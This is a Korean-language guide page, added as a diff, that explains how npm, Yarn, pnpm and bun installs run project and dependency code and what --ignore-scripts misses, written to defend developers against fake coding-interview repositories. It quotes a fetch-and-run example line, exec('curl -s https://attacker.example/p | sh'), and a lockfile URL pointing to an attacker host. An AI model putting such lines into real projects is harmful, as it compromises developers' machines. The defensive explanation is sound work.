@@ -1,0 +1,79 @@
+title: npm install이 실제로 실행하는 것과 --ignore-scripts가 놓치는 것
+description: npm, yarn, pnpm, bun install에서 설치 스크립트, 의존성, .npmrc, 잠금 파일이 코드를 실행하는 방법과 --ignore-scripts의 한계.
+---
+<article class="prose">
+  <h1>npm install이 실제로 실행하는 것과 <code>--ignore-scripts</code>가 놓치는 것</h1>
+  <p class="lede">"<code>npm install</code>과 <code>npm start</code>를 실행하세요"는 가짜 코딩 테스트에서 가장 흔한 지시입니다. 두 명령 모두 사용자가 코드 한 줄을 쓰기도 전에 프로젝트의 코드를 실행하며, 설치만으로도 충분할 수 있습니다.</p>
+
+  <h2>프로젝트의 설치 스크립트</h2>
+  <p><code>package.json</code>은 <code>npm install</code>과 <code>npm ci</code> 중에 npm이 사용자의 권한과 환경 변수로 저절로 실행하는 스크립트를 지정할 수 있습니다:</p>
+  <table>
+    <thead><tr><th>스크립트</th><th>실행 시점</th></tr></thead>
+    <tbody>
+      <tr><td><code>preinstall</code></td><td>프로젝트의 의존성이 설치되기 전.</td></tr>
+      <tr><td><code>install</code>, <code>postinstall</code></td><td>의존성이 설치된 뒤.</td></tr>
+      <tr><td><code>prepare</code>(<code>preprepare</code> 및 <code>postprepare</code> 포함)</td><td>프로젝트에서 인수 없는 <code>npm install</code>이 끝날 때.</td></tr>
+    </tbody>
+  </table>
+  <p>스크립트 줄은 <code>"postinstall": "node scripts/setup.js"</code>처럼 짧고 무해해 보이는 경우가 많습니다. 중요한 것은 그 줄이 실행하는 파일입니다. 설치하기 전에 <code>scripts/setup.js</code>와 그 파일이 불러오는 모든 것을 읽으십시오.</p>
+  <pre><code>{
+  "scripts": {
+    "postinstall": "node scripts/check-env.js",
+    "start": "node server.js"
+  }
+}</code></pre>
+  <p>예를 들어 <code>check-env.js</code>는 그럴듯한 확인 코드 수백 줄 사이에 묻힌 <code>require('child_process').exec('curl -s https://attacker.example/p | sh')</code> 한 줄 외에는 아무것도 하지 않을 수 있습니다.</p>
+
+  <h2>의존성도 스크립트를 실행합니다</h2>
+  <ul>
+    <li>npm이 설치하는 모든 패키지에는 자체 <code>preinstall</code>, <code>install</code>, <code>postinstall</code> 스크립트가 있을 수 있으며, npm은 이를 실행합니다.</li>
+    <li><code>binding.gyp</code> 파일이 있고 설치 스크립트가 없는 패키지에도 설치 스크립트가 생깁니다. npm은 패키지의 네이티브 코드를 빌드하는 <code>node-gyp rebuild</code>를 실행합니다.</li>
+    <li>git 저장소에서 가져온 의존성은 먼저 사용자의 컴퓨터에서 패키징되며, 이때 그 <code>prepare</code> 스크립트가 실행됩니다.</li>
+  </ul>
+  <p>따라서 프로젝트 자체에 의심스러운 스크립트가 없어도 됩니다. 낯선 의존성 하나면 충분하고, 비슷하게 생긴 이름(<code>expresss</code>, <code>react-dom-utils</code>)은 놓치기 쉽습니다. GitStrip은 의존성을 판단하지 않습니다. <a href="/rules/residual-dependencies/">악성 의존성</a>을 참고하십시오.</p>
+
+  <h2>Yarn, pnpm 및 bun</h2>
+  <ul>
+    <li><strong>Yarn</strong>은 프로젝트와 의존성의 설치 스크립트를 실행합니다. Yarn 2 이상은 <code>enableScripts: false</code>로 의존성 스크립트를 끌 수 있지만, 프로젝트의 <code>.yarnrc.yml</code>에 있는 <code>yarnPath</code>는 모든 <code>yarn</code> 명령이 Yarn 자체 대신 프로젝트의 JavaScript 파일을 실행하게 만듭니다.</li>
+    <li><strong>pnpm</strong>은 프로젝트 자체의 설치 스크립트를 실행합니다. pnpm 10부터 의존성의 스크립트는 승인 목록에 있는 패키지에 대해서만 실행되는데, 프로젝트 자체의 <code>package.json</code>이나 <code>pnpm-workspace.yaml</code>이 패키지를 그 목록에 넣을 수 있습니다. 프로젝트의 <code>.pnpmfile.cjs</code>는 pnpm이 설치할 때마다 실행하는 JavaScript입니다.</li>
+    <li><strong>bun</strong>은 프로젝트 자체의 설치 스크립트를 실행합니다. 의존성의 스크립트는 <code>trustedDependencies</code>에 있는 패키지(와 인기 패키지의 기본 목록)에 대해서만 실행하는데, <code>trustedDependencies</code>는 프로젝트의 <code>package.json</code>에 있습니다.</li>
+  </ul>
+  <p>어디서나 패턴은 같습니다. 더 안전한 기본값은 사용자가 선택하지 않은 의존성으로부터 보호해 줄 뿐, 받은 프로젝트로부터는 보호해 주지 않습니다. 프로젝트가 원하는 것은 무엇이든 승인할 수 있기 때문입니다.</p>
+
+  <h2>프로젝트의 설정 파일</h2>
+  <ul>
+    <li><strong><code>.npmrc</code></strong>는 <code>script-shell</code>을 설정해 npm이 실행하는 모든 스크립트가 프로젝트가 고른 프로그램을 거치게 하고, <code>registry</code>를 설정해 모든 패키지를 다른 서버에서 받게 할 수 있습니다. 프로젝트의 <code>.npmrc</code>는 사용자 자신의 <code>~/.npmrc</code>보다 우선하므로, 프로젝트의 <code>ignore-scripts=false</code>가 홈 폴더의 <code>ignore-scripts=true</code>를 무효로 만듭니다.</li>
+    <li><strong><code>.yarnrc.yml</code></strong>, <strong><code>.pnpmfile.cjs</code></strong>, <strong><code>bunfig.toml</code></strong>은 다른 도구에서 같은 역할을 합니다.</li>
+  </ul>
+  <p>GitStrip은 정리된 사본에서 이 파일들을 동봉된 Yarn 릴리스와 함께 제거합니다(<a href="/rules/package-manager-config/">패키지 관리자 설정</a>).</p>
+
+  <h2>동봉된 node_modules</h2>
+  <p>과제에 <code>node_modules</code>를 함께 보낼 필요는 전혀 없습니다. 함께 왔다면 <code>package.json</code>에 뭐라고 적혀 있든 그 안의 코드는 보낸 사람이 넣은 것입니다. npm은 이미 설치된 것처럼 보이는 패키지를 그대로 둘 수 있습니다. 또한 npm 스크립트는 <code>node_modules/.bin</code>을 경로의 맨 앞에 두므로, <code>"start": "vite"</code>는 진짜가 아니라 동봉된 폴더의 <code>vite</code>를 실행합니다. 폴더를 삭제하고 설치 과정에서 레지스트리로부터 다시 만들게 하십시오. GitStrip은 이 폴더를 제거하며(<a href="/rules/node-modules/">동봉된 node_modules</a>), <code>.next</code>나 <code>.output</code> 같은 빌드 결과물도 마찬가지입니다(<a href="/rules/build-output/">빌드 결과물</a>).</p>
+
+  <h2>다른 주소를 가리키는 잠금 파일</h2>
+  <p>잠금 파일은 각 패키지를 어디서 다운로드하는지 기록합니다. <code>package-lock.json</code>과 <code>yarn.lock</code>에는 패키지마다 <code>resolved</code> 주소가 있고, <code>pnpm-lock.yaml</code>은 <code>tarball</code>을 지정할 수 있으며, <code>package.json</code> 자체도 URL이나 git 저장소로 의존성을 지정할 수 있습니다. <code>lodash</code> 같은 익숙한 이름이 일치하는 무결성 해시와 함께 <code>https://attacker.example/lodash-4.17.21.tgz</code>를 가리킬 수 있으며, 그래도 의존성 목록은 평범해 보입니다.</p>
+  <pre><code>grep -n -E '"resolved"|tarball' package-lock.json pnpm-lock.yaml 2&gt;/dev/null | grep -v -E 'registry\.npmjs\.org'</code></pre>
+  <p>GitStrip은 공개 npm 레지스트리나 PyPI가 아닌 모든 주소를 나열합니다(<a href="/rules/dependency-source/">공개 레지스트리 밖에서 오는 의존성</a>). 확인하지 않았다면 설치하기 전에 잠금 파일을 삭제하십시오.</p>
+
+  <h2>그래도 <code>npm start</code>는 프로젝트를 실행합니다</h2>
+  <p>모든 설치 스크립트를 막아도 <code>npm start</code>는 프로젝트의 코드를 실행합니다. 그것이 이 명령의 역할입니다. 또한 <code>prestart</code>와 <code>poststart</code>도 실행하며, <code>start</code> 스크립트가 없더라도 <code>server.js</code>가 있으면 <code>node server.js</code>를 실행합니다. <code>npm test</code>, <code>npm run dev</code>, <code>npx</code>, 편집기의 테스트 실행기도 마찬가지입니다. 가짜 면접에서 페이로드는 서버 시작 코드나 그 코드가 불러오는 config 파일에 있는 경우가 많습니다(<a href="/rules/residual-project-code/">프로젝트 자체 코드 속의 악성 코드</a>).</p>
+
+  <h2><code>--ignore-scripts</code>가 하는 일과 하지 않는 일</h2>
+  <p><code>npm install --ignore-scripts</code>(또는 <code>npm ci --ignore-scripts</code>)는 프로젝트와 모든 의존성의 설치 스크립트를 건너뜁니다. pnpm, bun, Yarn 1에도 같은 플래그가 있으며, Yarn 2 이상은 <code>yarn install --mode=skip-build</code>를 사용합니다. 명령줄에서 지정하면 프로젝트의 어떤 <code>.npmrc</code>보다도 우선합니다. 사용할 가치가 있습니다. 하지만 다음은 하지 않습니다:</p>
+  <ul>
+    <li><code>npm start</code>, <code>npm test</code> 또는 <code>npm run</code>이 지정한 스크립트를 실행하는 것을 막지 않습니다(<code>pre</code> 및 <code>post</code> 스크립트만 건너뜁니다).</li>
+    <li>프로젝트가 의존성을 불러올 때 그 코드가 무엇을 하는지 확인하지 않습니다.</li>
+    <li>다른 레지스트리나 주소에서 패키지를 받는 것을 막지 않습니다.</li>
+    <li>동봉된 <code>node_modules</code>, git 훅, 편집기 작업, <code>.pnpmfile.cjs</code>에는 도움이 되지 않습니다.</li>
+    <li>프로젝트에 정말로 빌드 단계가 필요하다면 프로젝트를 작동하게 해 주지 않으며, 이는 "그냥 플래그 없이 실행하세요"로 이어질 수 있습니다.</li>
+  </ul>
+
+  <h2>더 안전한 순서</h2>
+  <ol class="steps">
+    <li><strong>먼저 GitStrip으로 프로젝트를 확인하십시오.</strong> 설치 스크립트를 그것이 실행하는 파일과 함께 보여 주고, 패키지 관리자 설정과 동봉된 폴더를 제거하고, 잠금 파일의 다른 주소를 표시하며, <a href="/ko/guides/the-other-branch-trick/">다른 브랜치</a>에 추가된 설치 스크립트에 대해 경고합니다(<a href="/rules/npm-lifecycle/">npm 설치 스크립트</a>, <a href="/rules/project-hook-folder/">git 훅을 켜는 스크립트</a>).</li>
+    <li><strong>스크립트와 시작 코드를 읽으십시오.</strong> 어디를 봐야 하는지는 <a href="/ko/guides/check-a-project-by-hand/">프로젝트를 직접 확인하는 방법</a>에서 보여 줍니다.</li>
+    <li><strong>설치와 앱 실행은 <a href="/docs/sandbox/">샌드박스</a>에서 하십시오.</strong> GitStrip은 <code>npm install &amp;&amp; npm start</code> 같은 명령을 제안하고, 사용자의 파일, 키 또는 계정을 볼 수 없는 Linux 가상 머신에서 실행합니다.</li>
+    <li><strong>꼭 자신의 컴퓨터에 설치해야 한다면</strong> 확인하지 않은 잠금 파일을 삭제한 뒤 <code>--ignore-scripts</code>를 사용하고, 코드를 읽기 전까지는 여전히 앱을 시작하지 마십시오.</li>
+  </ol>
+  <p class="quiet">Composer에도 같은 문제가 있습니다. <code>composer install</code>은 <code>composer.json</code>의 스크립트를 실행합니다. 스크립트를 읽기 전까지는 <code>composer install --no-scripts --no-plugins</code>를 사용하십시오(<a href="/rules/composer-scripts/">Composer 설치 스크립트</a>).</p>
+</article>
